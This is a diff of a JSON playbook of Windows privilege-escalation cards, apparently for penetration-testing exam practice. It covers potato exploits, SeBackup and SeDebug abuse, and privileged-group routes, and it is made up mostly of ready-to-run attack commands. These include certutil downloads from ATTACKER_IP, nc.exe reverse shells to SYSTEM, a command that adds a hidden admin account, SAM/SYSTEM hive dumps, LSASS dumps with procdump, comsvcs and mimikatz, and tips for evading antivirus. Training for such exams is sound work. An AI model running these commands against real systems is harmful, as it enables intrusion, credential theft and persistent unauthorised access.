@@ -15603,7 +15603,7 @@
   "commands": [
    {
     "cmd": "whoami /all",
-    "explanation": "Who you are, your groups AND your privileges in one command - SeImpersonatePrivilege is the one to spot"
+    "explanation": "Who you are, your groups AND your privileges in one command - SeImpersonatePrivilege is the one to spot. SeImpersonate → card 5, SeBackup → 6, SeDebug → 7, Backup Operators/DnsAdmins/Server Operators etc → 8"
    },
    {
     "cmd": "systeminfo",
@@ -16018,6 +16018,411 @@
   "seeAlso": null
  },
  {
+  "id": "v3-sa-39",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Token & privilege abuse (Potatoes)",
+  "description": "SeImpersonatePrivilege in whoami /priv is the single most common Windows escalation on the exam. Four moves, in order: serve the binaries and start a listener on Kali, pull the potato and nc.exe to the box, run the potato with nc.exe as the payload, catch SYSTEM.",
+  "commands": [
+   {
+    "cmd": "whoami /priv",
+    "explanation": "On the box. SeImpersonatePrivilege (or SeAssignPrimaryTokenPrivilege) in the list - Enabled or Disabled, both count - is the green light. Absent means the potatoes do not apply at all"
+   },
+   {
+    "cmd": "cd ~/evil && sudo python3 -m http.server 80",
+    "explanation": "On KALI, first terminal. certutil's ERROR_WINHTTP_CANNOT_CONNECT means this was not running. ~/evil already holds PrintSpoofer64.exe, GodPotato-NET4.exe and nc.exe"
+   },
+   {
+    "cmd": "nc -lvnp 443",
+    "explanation": "On KALI, second terminal. The SYSTEM shell lands here"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe && certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe",
+    "explanation": "On the box: the potato and nc.exe. nc.exe is the payload - no msfvenom, no rev.exe to build. If certutil is blocked: powershell -c \"iwr http://ATTACKER_IP/nc.exe -o C:\\Windows\\Temp\\nc.exe\""
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PrintSpoofer",
+    "url": "https://github.com/itm4n/PrintSpoofer"
+   },
+   {
+    "label": "GodPotato",
+    "url": "https://github.com/BeichenDream/GodPotato"
+   },
+   {
+    "label": "JuicyPotatoNG",
+    "url": "https://github.com/antonioCoco/JuicyPotatoNG"
+   },
+   {
+    "label": "RoguePotato",
+    "url": "https://github.com/antonioCoco/RoguePotato"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Token Impersonation (SeImpersonate)",
+    "url": "https://usersince99.medium.com/windows-privilege-escalation-token-impersonation-seimpersonateprivilege-364b61017070"
+   },
+   {
+    "label": "Complete Windows PrivEsc",
+    "url": "https://0xarun.medium.com/complete-windows-privilege-escalation-9841d5ab82a6"
+   },
+   {
+    "label": "Windows PrivEsc: SeImpersonate",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-seimpersonateprivilege/"
+   },
+   {
+    "label": "Windows PrivEsc using Potato",
+    "url": "https://www.hackingarticles.in/privilege-escalation-on-windows-7810-server-2008-server-2012-using-potato/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Confirm the token privileges you hold and, where SeImpersonate is usable, turn it into a SYSTEM shell with a potato.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A reverse-shell payload staged (C:\\Windows\\Temp\\rev.exe) and a listener up, plus a way to transfer the potato binary"
+   }
+  ],
+  "expected": "whoami /priv lists SeImpersonatePrivilege. certutil prints **** Online **** then CertUtil: -URLCache command completed successfully. The potato prints [+] lines (found privilege, impersonated SYSTEM, CreateProcessAsUser OK) and the nc listener on Kali says connect to ... from ... then a prompt - whoami there is nt authority\\system.",
+  "interpretation": "Three things fail on this card and none of them is the technique. certutil CANNOT_CONNECT means the Kali HTTP server is not running or you are on the wrong port - start it in ~/evil and retry. 'The system cannot find the file' means the transfer before it failed, so never chain to the run step until certutil said completed successfully. A potato that prints its [+] lines but no shell arrives is the callback: egress (try port 80), or AV quarantined nc.exe - the whoami-to-file alternative separates the two. PrintSpoofer needs the Print Spooler service, which is on by default on Win10 and Server 2016/2019; GodPotato does not and covers Server 2022 and Win11, so if the first says the spooler is unavailable go straight to the second. Do not use -i from a WinRM, web or nc shell - it needs a console. Being listed is not the same as being usable: a Disabled SeImpersonate still works, the exploit enables it; only an absent one rules the vector out.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "The listener has a shell and whoami says nt authority\\system - you are done escalating on this host. Record it in Evidence, then: proof.txt and Windows post-exploitation."
+   },
+   {
+    "set": "review",
+    "when": "SeImpersonate is present but the shell did not land - check the HTTP server, the listener port, then the whoami-to-file proof, then switch potato. Come back after each change."
+   },
+   {
+    "set": "done_none",
+    "when": "No impersonation-class privilege is present - this vector does not apply, pivot to services, credentials or the kernel. COMPLETE.",
+    "next": "v3-sa-40"
+   },
+   {
+    "set": "blocked",
+    "when": "Both potatoes are quarantined by AV the moment they land - note it and work another vector; return if you find a way to disable AV."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "PrintSpoofer, Win10 / Server 2016-2019: runs nc.exe as SYSTEM, your listener gets the shell. Use -c with a callback, not -i: -i only works from a real console and hangs over WinRM or a web shell"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/GodPotato-NET4.exe C:\\Windows\\Temp\\gp.exe && C:\\Windows\\Temp\\gp.exe -cmd \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "explanation": "GodPotato, Server 2022 / Win11 / anything where PrintSpoofer says the spooler is off or fails. Needs .NET 4 - which every modern build has"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\ps.exe -i -c cmd",
+    "explanation": "PrintSpoofer interactive: only from an RDP or local console session. Gives you the SYSTEM cmd in the same window, no listener needed"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\gp.exe -cmd \"cmd /c whoami > C:\\Windows\\Temp\\sys.txt\" && type C:\\Windows\\Temp\\sys.txt",
+    "explanation": "Proof that the potato works before the shell: nt authority\\system in the file means the only remaining problem is the callback (egress, AV eating nc.exe)"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\gp.exe -cmd \"cmd /c net user hacker Passw0rd! /add && net localgroup administrators hacker /add\"",
+    "explanation": "No callback possible at all: add a local admin as SYSTEM and come back in over RDP / WinRM / psexec with it"
+   },
+   {
+    "cmd": "whoami /groups",
+    "explanation": "No SeImpersonate: check the groups instead - Backup Operators, DnsAdmins, Server Operators have their own card"
+   }
+  ],
+  "install": "PrintSpoofer64.exe (itm4n v1.0) and GodPotato-NET4.exe (BeichenDream v1.20) are in ~/evil on this Kali alongside nc.exe, so serving ~/evil covers the whole card offline. SweetPotato and JuicyPotatoNG are not staged - the two above cover every build on the exam.",
+  "workflow": true,
+  "seeAlso": null
+ },
+ {
+  "id": "v3-wpe-1",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "SeBackupPrivilege exploitation",
+  "description": "Backup Operators and accounts with SeBackupPrivilege can read ANY file on the system, including SAM/SYSTEM hives and the AD database (ntds.dit). Instant credential dump.",
+  "commands": [
+   {
+    "cmd": "whoami /priv | findstr /i backup",
+    "explanation": "Confirm you actually hold SeBackupPrivilege"
+   },
+   {
+    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
+    "explanation": "Save the SAM and SYSTEM hives to disk using that privilege"
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak LOCAL",
+    "explanation": "On Kali, extract the local NTLM hashes from the saved hives"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows PrivEsc: SeBackupPrivilege",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-sebackupprivilege/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Use SeBackupPrivilege to read the SAM/SYSTEM hives (or ntds.dit) and dump hashes offline.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "The hive files pulled back to Kali, where impacket-secretsdump runs"
+   }
+  ],
+  "expected": "whoami /priv shows SeBackupPrivilege (ideally Enabled). reg save writes sam.bak and sys.bak. secretsdump on Kali prints local account NTLM hashes including the Administrator line, which you then use for pass-the-hash.",
+  "interpretation": "This is only live if SeBackupPrivilege is actually present - listed and enabled - so verify first rather than assuming the group implies it. The privilege lets you read files the ACL would otherwise deny, which is exactly why reg save of the locked SAM/SYSTEM hives works here. The Administrator hash from secretsdump is usually meant for pass-the-hash to this or another host rather than cracking. On a domain controller the real target is ntds.dit (via robocopy /B or diskshadow), which yields every domain hash - but on a standalone box the SAM is the point. Transfer the hive files out and parse them on Kali; parsing on the target is unnecessary and noisier.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Hives dumped and secretsdump produced the local hashes - pass-the-hash as Administrator. Record it in Evidence, then: SeDebugPrivilege exploitation."
+   },
+   {
+    "set": "review",
+    "when": "SeBackupPrivilege is present but reg save or the copy failed - check the output path and that the privilege is enabled."
+   },
+   {
+    "set": "done_none",
+    "when": "The privilege is not actually held - this card does not apply, check other privileges."
+   },
+   {
+    "set": "blocked",
+    "when": "Hive files will not transfer back to Kali - find another exfil path before parsing. Note what is missing, and come back when you have it."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "robocopy /B C:\\Windows\\NTDS C:\\Windows\\Temp ntds.dit",
+    "explanation": "Copy ntds.dit with the backup flag - the full AD database, relevant on a DC"
+   },
+   {
+    "cmd": "diskshadow /s C:\\Windows\\Temp\\shadow.txt",
+    "explanation": "diskshadow route: create a VSS copy to reach ntds.dit when a direct copy is locked"
+   },
+   {
+    "cmd": "whoami /priv | findstr /i SeRestore",
+    "explanation": "SeRestorePrivilege is the write-anywhere twin: with it enabled you can overwrite any file, so replacing C:\\Windows\\System32\\utilman.exe with cmd.exe and pressing Win+U on the lock screen gives SYSTEM. Needs a tool that enables the privilege (EnableAllTokenPrivs.ps1 or SeRestoreAbuse) and an RDP or console session"
+   }
+  ],
+  "conditional": {
+   "when": "whoami /priv shows SeBackupPrivilege, or you are in the Backup Operators group"
+  },
+  "seeAlso": null
+ },
+ {
+  "id": "v3-wpe-2",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "SeDebugPrivilege exploitation",
+  "description": "SeDebugPrivilege lets you debug (and inject into) ANY process, including SYSTEM processes. Dump LSASS for credentials, or inject shellcode into a SYSTEM process.",
+  "commands": [
+   {
+    "cmd": "whoami /priv | findstr /i debug",
+    "explanation": "Confirm you hold SeDebugPrivilege"
+   },
+   {
+    "cmd": "procdump.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+    "explanation": "Dump LSASS memory with procdump"
+   },
+   {
+    "cmd": "pypykatz lsa minidump lsass.dmp",
+    "explanation": "Parse the dump on Kali with pypykatz to pull out credentials"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   },
+   {
+    "label": "pypykatz",
+    "url": "https://github.com/skelsec/pypykatz"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows PrivEsc: SeDebugPrivilege",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-sedebugprivilege/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Use SeDebugPrivilege to dump LSASS and recover cached credentials and hashes.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "The LSASS dump pulled back to Kali for pypykatz, or mimikatz staged on the target"
+   }
+  ],
+  "expected": "whoami /priv shows SeDebugPrivilege. A successful LSASS dump writes a multi-megabyte .dmp. pypykatz (or mimikatz) prints logon sessions with NTLM hashes, and sometimes cleartext (WDigest/credman) and Kerberos tickets.",
+  "interpretation": "SeDebugPrivilege normally comes with local admin, and the real-world blocker here is almost always defensive, not technical: Defender and most EDR flag procdump against lsass.exe and mimikatz on sight, so a dump that is blocked or empty is a tooling problem, not evidence that no credentials exist. The built-in comsvcs.dll MiniDump route avoids dropping procdump and often slips past simpler controls. On modern builds LSASS protection (PPL/Credential Guard) can prevent the dump even with the privilege - that is a real blocker to note, not a clean negative. Parse the dump offline on Kali so an AV on the target never sees mimikatz. Any plaintext or hash you recover is a reuse candidate against other accounts and hosts.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "LSASS dumped and parsed into hashes or plaintext - use them here and test reuse elsewhere. Record it in Evidence."
+   },
+   {
+    "set": "review",
+    "when": "SeDebugPrivilege is present but the dump was empty or truncated - try the comsvcs route or check for LSASS protection."
+   },
+   {
+    "set": "done_none",
+    "when": "The privilege is not held - this card does not apply. COMPLETE."
+   },
+   {
+    "set": "blocked",
+    "when": "AV kills the dump tool, or LSASS is PPL/Credential Guard protected - use an evasive method or another vector."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).Id C:\\Windows\\Temp\\lsass.dmp full",
+    "explanation": "Dump LSASS with the built-in comsvcs.dll MiniDump - no external tool to drop",
+    "note": "Often evades simpler AV than procdump; still blocked by LSASS protection."
+   },
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\"",
+    "explanation": "mimikatz on the target: dump in-memory creds directly",
+    "note": "privilege::debug works from an elevated admin cmd (not only SYSTEM); very commonly caught by AV."
+   }
+  ],
+  "conditional": {
+   "when": "whoami /priv shows SeDebugPrivilege (typically when you are already local admin or an equivalent context)"
+  },
+  "seeAlso": [
+   {
+    "id": "v3-adx-6",
+    "title": "LSASS credential dump methods",
+    "why": "the full set of LSASS dump methods"
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-42b",
+  "phase": "Standalone: Windows Privilege Escalation",
+  "title": "Privileged group abuse",
+  "description": "Membership in Backup Operators, Server Operators, or Print Operators grants unique privilege escalation paths.",
+  "commands": [
+   {
+    "cmd": "whoami /groups",
+    "explanation": "List your group memberships - look for Backup Operators, DnsAdmins, Server Operators, Print Operators"
+   },
+   {
+    "cmd": "net localgroup \"Backup Operators\"",
+    "explanation": "If you are in Backup Operators, confirm the membership"
+   },
+   {
+    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
+    "explanation": "Backup Operators can back up any file: dump the SAM and SYSTEM hives"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "Seatbelt",
+    "url": "https://github.com/GhostPack/Seatbelt"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: Windows PrivEsc",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-windows-privesc-cheatsheet-1c71a792f545"
+   }
+  ],
+  "kind": "check",
+  "objective": "Turn membership in a privileged Windows group into SYSTEM or a credential dump by using the right the group grants.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "whoami /groups lists your SIDs and group names. A privileged group here is the whole finding. For Backup Operators, the reg save commands write sam.bak and sys.bak, which you then run through secretsdump on Kali.",
+  "interpretation": "Each group grants a specific, different path, so identify which one you are in before choosing an action. Backup Operators holds SeBackupPrivilege, so it can read the SAM/SYSTEM hives for an offline hash dump - the SeBackupPrivilege card covers the same technique in detail. A group like Server Operators or Print Operators grants its own route - treat the group name as the pointer to which technique applies, not as an instant win. DnsAdmins is a domain-controller route and lives in the AD set.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A privileged group plus a working technique for it (hash dump) - escalate and record the result. Record it in Evidence."
+   },
+   {
+    "set": "done_none",
+    "when": "whoami /groups shows only ordinary groups - no privileged-group vector, move on."
+   },
+   {
+    "set": "review",
+    "when": "You are in a privileged group but the technique needs a condition you have not met - verify feasibility. Come back after a foothold, a credential or a tunnel."
+   },
+   {
+    "set": "blocked",
+    "when": "The group route needs a service restart you cannot trigger - look for another vector."
+   }
+  ],
+  "alternatives": [],
+  "seeAlso": null
+ },
+ {
   "id": "v3-sa-37",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Run WinPEAS / PowerUp / Seatbelt",
@@ -16334,723 +16739,6 @@
   "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py."
  },
  {
-  "id": "v3-sa-38",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "title": "Service misconfigurations",
-  "description": "Windows services running as SYSTEM with weak permissions (writable binary path, unquoted paths with spaces, writable service config) are top privesc vectors.",
-  "commands": [
-   {
-    "cmd": "accesschk.exe -uwcqv \"Authenticated Users\" * /accepteula",
-    "explanation": "accesschk sweep: list services whose configuration is writable by Authenticated Users - the fastest route to a real finding"
-   },
-   {
-    "cmd": "sc qc <ServiceName>",
-    "explanation": "Query one candidate service: read BINARY_PATH_NAME and the SERVICE_START_NAME it runs as"
-   },
-   {
-    "cmd": "icacls \"C:\\Program Files\\VulnService\\service.exe\"",
-    "explanation": "Check the service binary ACL - if your user can write it, you can replace it"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Windows PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
-   },
-   {
-    "label": "LOLBAS",
-    "url": "https://lolbas-project.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "PowerSploit / PowerUp",
-    "url": "https://github.com/PowerShellMafia/PowerSploit"
-   },
-   {
-    "label": "SharpUp",
-    "url": "https://github.com/GhostPack/SharpUp"
-   },
-   {
-    "label": "PrivescCheck",
-    "url": "https://github.com/itm4n/PrivescCheck"
-   }
-  ],
-  "guides": [
-   {
-    "label": "Complete Windows PrivEsc",
-    "url": "https://0xarun.medium.com/complete-windows-privilege-escalation-9841d5ab82a6"
-   },
-   {
-    "label": "Windows PrivEsc: Unquoted Service Path",
-    "url": "https://www.hackingarticles.in/windows-privilege-escalation-unquoted-service-path/"
-   }
-  ],
-  "kind": "check",
-  "objective": "Find a SYSTEM service whose binary, config or binary path you can actually modify and whose restart you can trigger.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "accesschk.exe transferred in, for the writable-service sweep (not present by default)"
-   }
-  ],
-  "expected": "accesschk prints the services it can write with RW markers. sc qc prints BINARY_PATH_NAME, SERVICE_START_NAME (LocalSystem is the prize) and START_TYPE. icacls prints the ACL, where (F) or (W) for your user or a group you are in is the finding.",
-  "interpretation": "Three separate things must all be true before this is exploitable, and listing candidates proves none of them on its own. You need a write primitive (writable service binary, writable binpath config, or - for the unquoted case - a writable intermediate directory), AND the service must run as SYSTEM or another higher-privileged account, AND you must be able to restart it (sc stop/start succeeds, or it auto-starts at boot and you can wait/trigger a reboot). A writable service you cannot restart is not a win yet. The unquoted-path line (wmic) just lists paths with spaces and no quotes; that is a lead, not a finding, until you confirm a writable directory on the path - the dedicated unquoted-path card covers that. SERVICE_START_NAME showing a low-privileged or the same account you already hold means escalating it gains you nothing.\n\nIf you can replace the binary but cannot restart the service, you are not finished: a service set to start automatically plus SeShutdownPrivilege means shutdown /r /t 0 restarts it for you. CIM queries are also frequently denied to a non-administrator over WinRM, so an empty service list may be your shell rather than the host.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A SYSTEM/high-priv service you can modify AND restart - build the payload and take it to exploitation. Record it in Evidence, then: Token & privilege abuse."
-   },
-   {
-    "set": "done_none",
-    "when": "Every service checked is either non-writable, runs as your own/low privilege, or cannot be restarted - no service vector here. COMPLETE.",
-    "next": "v3-sa-39"
-   },
-   {
-    "set": "review",
-    "when": "A writable or unquoted candidate exists but you have not confirmed restart rights or the writable directory - verify before calling it a finding. Come back after a foothold, a credential or a tunnel."
-   },
-   {
-    "set": "blocked",
-    "when": "accesschk is blocked by AV and sc/icacls are restricted - fall back to PowerUp/WinPEAS service checks. Note what is missing, and come back when you have it."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "Get-CimInstance -ClassName win32_service | Select Name,State,PathName | Where-Object {$_.State -like 'Running'}",
-    "explanation": "Every running service with its binary path - the list you then check with icacls"
-   },
-   {
-    "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerUp.ps1; Get-ModifiableServiceFile; Get-UnquotedService\"",
-    "explanation": "PowerUp finds both classes at once. Get-ModifiablePath misses paths that carry arguments, so confirm by hand"
-   },
-   {
-    "cmd": "wmic service get name,displayname,pathname,startmode | findstr /i \"auto\" | findstr /i /v \"c:\\windows\"",
-    "explanation": "wmic sweep for unquoted service paths that auto-start and sit outside C:\\Windows",
-    "note": "A hit is only exploitable with a writable directory on the path - see the dedicated unquoted-path card."
-   },
-   {
-    "cmd": "sc config <ServiceName> binpath= \"C:\\Windows\\Temp\\rev.exe\"",
-    "explanation": "If the service CONFIG is writable, repoint its binpath at your payload",
-    "note": "Overwrites the service binary path - note the original to restore it."
-   },
-   {
-    "cmd": "sc stop <ServiceName> && sc start <ServiceName>",
-    "explanation": "Restart the service to execute your payload as its account",
-    "note": "Needs permission to stop/start it, or a reboot you can trigger."
-   }
-  ],
-  "install": "accesschk.exe is not on this Kali or on the target - get Sysinternals AccessChk from Microsoft before the exam and transfer it. The PowerShell and wmic alternatives below need nothing transferred.",
-  "seeAlso": null
- },
- {
-  "id": "v3-sa-39",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "title": "Token & privilege abuse (Potatoes)",
-  "description": "SeImpersonatePrivilege in whoami /priv is the single most common Windows escalation on the exam. Four moves, in order: serve the binaries and start a listener on Kali, pull the potato and nc.exe to the box, run the potato with nc.exe as the payload, catch SYSTEM.",
-  "commands": [
-   {
-    "cmd": "whoami /priv",
-    "explanation": "On the box. SeImpersonatePrivilege (or SeAssignPrimaryTokenPrivilege) in the list - Enabled or Disabled, both count - is the green light. Absent means the potatoes do not apply at all"
-   },
-   {
-    "cmd": "cd ~/evil && sudo python3 -m http.server 80",
-    "explanation": "On KALI, first terminal. certutil's ERROR_WINHTTP_CANNOT_CONNECT means this was not running. ~/evil already holds PrintSpoofer64.exe, GodPotato-NET4.exe and nc.exe"
-   },
-   {
-    "cmd": "nc -lvnp 443",
-    "explanation": "On KALI, second terminal. The SYSTEM shell lands here"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe && certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe",
-    "explanation": "On the box: the potato and nc.exe. nc.exe is the payload - no msfvenom, no rev.exe to build. If certutil is blocked: powershell -c \"iwr http://ATTACKER_IP/nc.exe -o C:\\Windows\\Temp\\nc.exe\""
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Windows PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
-   },
-   {
-    "label": "LOLBAS",
-    "url": "https://lolbas-project.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "PrintSpoofer",
-    "url": "https://github.com/itm4n/PrintSpoofer"
-   },
-   {
-    "label": "GodPotato",
-    "url": "https://github.com/BeichenDream/GodPotato"
-   },
-   {
-    "label": "JuicyPotatoNG",
-    "url": "https://github.com/antonioCoco/JuicyPotatoNG"
-   },
-   {
-    "label": "RoguePotato",
-    "url": "https://github.com/antonioCoco/RoguePotato"
-   }
-  ],
-  "guides": [
-   {
-    "label": "Token Impersonation (SeImpersonate)",
-    "url": "https://usersince99.medium.com/windows-privilege-escalation-token-impersonation-seimpersonateprivilege-364b61017070"
-   },
-   {
-    "label": "Complete Windows PrivEsc",
-    "url": "https://0xarun.medium.com/complete-windows-privilege-escalation-9841d5ab82a6"
-   },
-   {
-    "label": "Windows PrivEsc: SeImpersonate",
-    "url": "https://www.hackingarticles.in/windows-privilege-escalation-seimpersonateprivilege/"
-   },
-   {
-    "label": "Windows PrivEsc using Potato",
-    "url": "https://www.hackingarticles.in/privilege-escalation-on-windows-7810-server-2008-server-2012-using-potato/"
-   }
-  ],
-  "kind": "check",
-  "objective": "Confirm the token privileges you hold and, where SeImpersonate is usable, turn it into a SYSTEM shell with a potato.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "A reverse-shell payload staged (C:\\Windows\\Temp\\rev.exe) and a listener up, plus a way to transfer the potato binary"
-   }
-  ],
-  "expected": "whoami /priv lists SeImpersonatePrivilege. certutil prints **** Online **** then CertUtil: -URLCache command completed successfully. The potato prints [+] lines (found privilege, impersonated SYSTEM, CreateProcessAsUser OK) and the nc listener on Kali says connect to ... from ... then a prompt - whoami there is nt authority\\system.",
-  "interpretation": "Three things fail on this card and none of them is the technique. certutil CANNOT_CONNECT means the Kali HTTP server is not running or you are on the wrong port - start it in ~/evil and retry. 'The system cannot find the file' means the transfer before it failed, so never chain to the run step until certutil said completed successfully. A potato that prints its [+] lines but no shell arrives is the callback: egress (try port 80), or AV quarantined nc.exe - the whoami-to-file alternative separates the two. PrintSpoofer needs the Print Spooler service, which is on by default on Win10 and Server 2016/2019; GodPotato does not and covers Server 2022 and Win11, so if the first says the spooler is unavailable go straight to the second. Do not use -i from a WinRM, web or nc shell - it needs a console. Being listed is not the same as being usable: a Disabled SeImpersonate still works, the exploit enables it; only an absent one rules the vector out.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "The listener has a shell and whoami says nt authority\\system - you are done escalating on this host. Record it in Evidence, then: proof.txt and Windows post-exploitation."
-   },
-   {
-    "set": "review",
-    "when": "SeImpersonate is present but the shell did not land - check the HTTP server, the listener port, then the whoami-to-file proof, then switch potato. Come back after each change."
-   },
-   {
-    "set": "done_none",
-    "when": "No impersonation-class privilege is present - this vector does not apply, pivot to services, credentials or the kernel. COMPLETE.",
-    "next": "v3-sa-40"
-   },
-   {
-    "set": "blocked",
-    "when": "Both potatoes are quarantined by AV the moment they land - note it and work another vector; return if you find a way to disable AV."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
-    "explanation": "PrintSpoofer, Win10 / Server 2016-2019: runs nc.exe as SYSTEM, your listener gets the shell. Use -c with a callback, not -i: -i only works from a real console and hangs over WinRM or a web shell"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/GodPotato-NET4.exe C:\\Windows\\Temp\\gp.exe && C:\\Windows\\Temp\\gp.exe -cmd \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
-    "explanation": "GodPotato, Server 2022 / Win11 / anything where PrintSpoofer says the spooler is off or fails. Needs .NET 4 - which every modern build has"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\ps.exe -i -c cmd",
-    "explanation": "PrintSpoofer interactive: only from an RDP or local console session. Gives you the SYSTEM cmd in the same window, no listener needed"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\gp.exe -cmd \"cmd /c whoami > C:\\Windows\\Temp\\sys.txt\" && type C:\\Windows\\Temp\\sys.txt",
-    "explanation": "Proof that the potato works before the shell: nt authority\\system in the file means the only remaining problem is the callback (egress, AV eating nc.exe)"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\gp.exe -cmd \"cmd /c net user hacker Passw0rd! /add && net localgroup administrators hacker /add\"",
-    "explanation": "No callback possible at all: add a local admin as SYSTEM and come back in over RDP / WinRM / psexec with it"
-   },
-   {
-    "cmd": "whoami /groups",
-    "explanation": "No SeImpersonate: check the groups instead - Backup Operators, DnsAdmins, Server Operators have their own card"
-   }
-  ],
-  "install": "PrintSpoofer64.exe (itm4n v1.0) and GodPotato-NET4.exe (BeichenDream v1.20) are in ~/evil on this Kali alongside nc.exe, so serving ~/evil covers the whole card offline. SweetPotato and JuicyPotatoNG are not staged - the two above cover every build on the exam.",
-  "workflow": true,
